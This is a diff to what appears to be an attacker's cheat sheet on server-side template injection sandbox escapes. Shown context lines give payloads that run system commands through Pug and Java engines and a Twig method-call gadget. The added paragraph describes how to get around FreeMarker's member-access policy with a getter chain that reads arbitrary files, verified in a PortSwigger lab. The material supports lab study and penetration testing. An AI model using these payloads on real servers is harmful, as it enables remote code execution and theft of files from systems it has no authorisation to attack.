@@ -38,6 +38,8 @@ root.process.mainModule.require('child_process') # Pug (note 01)
 $class.inspect("java.lang.Runtime").type.getRuntime().exec("id")
 ```
 
+**Hardened Java engines (FreeMarker `DefaultMemberAccessPolicy`, verified in the PortSwigger sandboxed-FreeMarker EXPERT lab)** - the policy blacklists the *execution* primitives (`Class.newInstance`, `Constructor.newInstance`, `Method.invoke` - they render null/missing) while leaving the *lookups* open (`getProtectionDomain`, `.classLoader`, `loadClass`, `getMethod`, `getConstructor`). So the Kettle-era `?new()`/`Execute`/`newInstance` chains fail. The escape is to stop trying to instantiate and instead chain DIRECT getters on an in-scope live object to a static capability - e.g. a file read via `product.getClass().getProtectionDomain().getCodeSource().getLocation().toURI().resolve(path).toURL().openStream().readAllBytes()`. First MAP the sandbox (probe each primitive: renders = allowed, null/missing = blacklisted member, "not allowed" = resolver block), then route around the blocked step with a getter chain. See `engine-payloads.md` (FreeMarker).
+
 **Twig sandbox (PHP)** - `checkMethodAllowed` returns true for `Twig_TemplateInterface` objects, so `_self.displayBlock` becomes a universal method-call gadget (note 01):
 ```
 {{_self.displayBlock("id",[],{"id":[userObject,"vulnerableMethod"]})}}
